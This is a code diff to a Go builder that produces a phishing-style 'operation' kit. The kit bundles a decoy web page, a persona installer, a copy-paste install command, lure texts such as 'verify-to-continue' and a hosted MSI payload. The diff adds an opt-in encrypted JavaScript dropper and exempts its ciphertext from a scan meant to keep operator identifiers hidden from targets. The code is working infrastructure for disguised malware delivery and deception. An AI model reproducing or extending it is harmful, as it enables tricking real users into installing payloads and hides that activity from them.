@@ -2,6 +2,9 @@
 // operation turns inputs (a local Payload MSI, a Persona, a server base URL)
 // into the complete set of artifacts an Operator hosts for an operation.
 //
+// Documented output paths: CLI examples, including trailing-separator `-out`
+// forms, live in docs/pinning.md and docs/persona-packs.md.
+//
 // This boundary is the only automated test seam (spec #1): tests observe what
 // lands on disk, never how it got there. The GUI (ADR-0006) is a thin
 // shell over Build.
@@ -53,6 +56,10 @@ type Request struct {
 	// TenantStrings are operator-supplied strings (e.g., the tenant host) that
 	// must never appear in Target-visible text.
 	TenantStrings []string
+	// JSDropper enables the opt-in standalone encrypted JS Dropper artifact
+	// (ADR-0007, ADR-0008; issue #16). Off by default: disabled builds emit
+	// exactly the existing artifact set and upload list.
+	JSDropper bool
 }
 
 // Result reports what the boundary produced; tests and the GUI read the
@@ -140,6 +147,7 @@ func Build(req Request) (*Result, error) {
 	}
 	installCmd := installCommand(base, pack.InstallerFile)
 
+	serverFiles := pack.ServerFiles
 	artifacts := []artifact{
 		{path: filepath.Join(siteDir, "index.html"), body: decoyPage(pack, base, installCmd)},
 		{path: filepath.Join(siteDir, pack.InstallerFile), body: personaInstaller(pack, base)},
@@ -148,6 +156,14 @@ func Build(req Request) (*Result, error) {
 		{path: filepath.Join(stageDir, "lure-setup-completion.txt"), body: pack.Lures["setup-completion"] + "\n"},
 		{path: filepath.Join(stageDir, "lure-verify-to-continue.txt"), body: pack.Lures["verify-to-continue"] + "\n"},
 		{path: filepath.Join(stageDir, "microsoft-submission.txt"), body: submissionSteps(payload.sha256, !payload.pinnedAt.IsZero())},
+	}
+	if req.JSDropper {
+		name, body, err := jsDropperArtifact(pack, payload)
+		if err != nil {
+			return nil, err
+		}
+		serverFiles = append(append([]string(nil), pack.ServerFiles...), name)
+		artifacts = append(artifacts, artifact{path: filepath.Join(siteDir, name), body: body})
 	}
 	for _, a := range artifacts {
 		if err := os.MkdirAll(filepath.Dir(a.path), 0o755); err != nil {
@@ -169,7 +185,7 @@ func Build(req Request) (*Result, error) {
 		PayloadSHA256:   payload.sha256,
 		PayloadBytes:    int64(len(payload.data)),
 		PayloadPinnedAt: payload.pinnedAt,
-		ServerFiles:     pack.ServerFiles,
+		ServerFiles:     serverFiles,
 		ServerBaseURL:   base,
 	}
 	raw, err := json.MarshalIndent(manifest, "", "  ")
@@ -185,7 +201,7 @@ func Build(req Request) (*Result, error) {
 	}
 	stageDir = ""
 
-	return &Result{KitDir: outDir, PayloadSHA256: payload.sha256, ServerFiles: pack.ServerFiles, PinnedAt: payload.pinnedAt}, nil
+	return &Result{KitDir: outDir, PayloadSHA256: payload.sha256, ServerFiles: serverFiles, PinnedAt: payload.pinnedAt}, nil
 }
 
 // missingParentDirs returns the ancestors of dir that do not exist yet, leaf
@@ -462,13 +478,20 @@ func checkForbidden(kitDir string, forbidden []string) error {
 			return err
 		}
 		// Binary assets (.msi payload, icon files) are exempt: the masquerade
-		// only has to hold for text a human reads.
+		// only has to hold for text a human reads. The JS Dropper's ciphertext
+		// tokens are exempt separately above (ADR-0007).
 		if d.IsDir() || strings.HasSuffix(path, ".msi") || strings.HasSuffix(path, ".ico") || strings.HasSuffix(path, ".png") {
 			return nil
 		}
 		data, err := os.ReadFile(path)
 		if err != nil {
 			return err
+		}
+		// ADR-0007: the standalone JS Dropper's AES-256-CBC ciphertext tokens
+		// are opaque encrypted copies, exempt like the pinned Payload bytes.
+		// The minimal plaintext launcher and every other byte remain scanned.
+		if strings.HasSuffix(path, ".js") {
+			data = []byte(stripDropperCiphertextTokens(string(data)))
 		}
 		lower := strings.ToLower(string(data))
 		for _, bad := range forbidden {
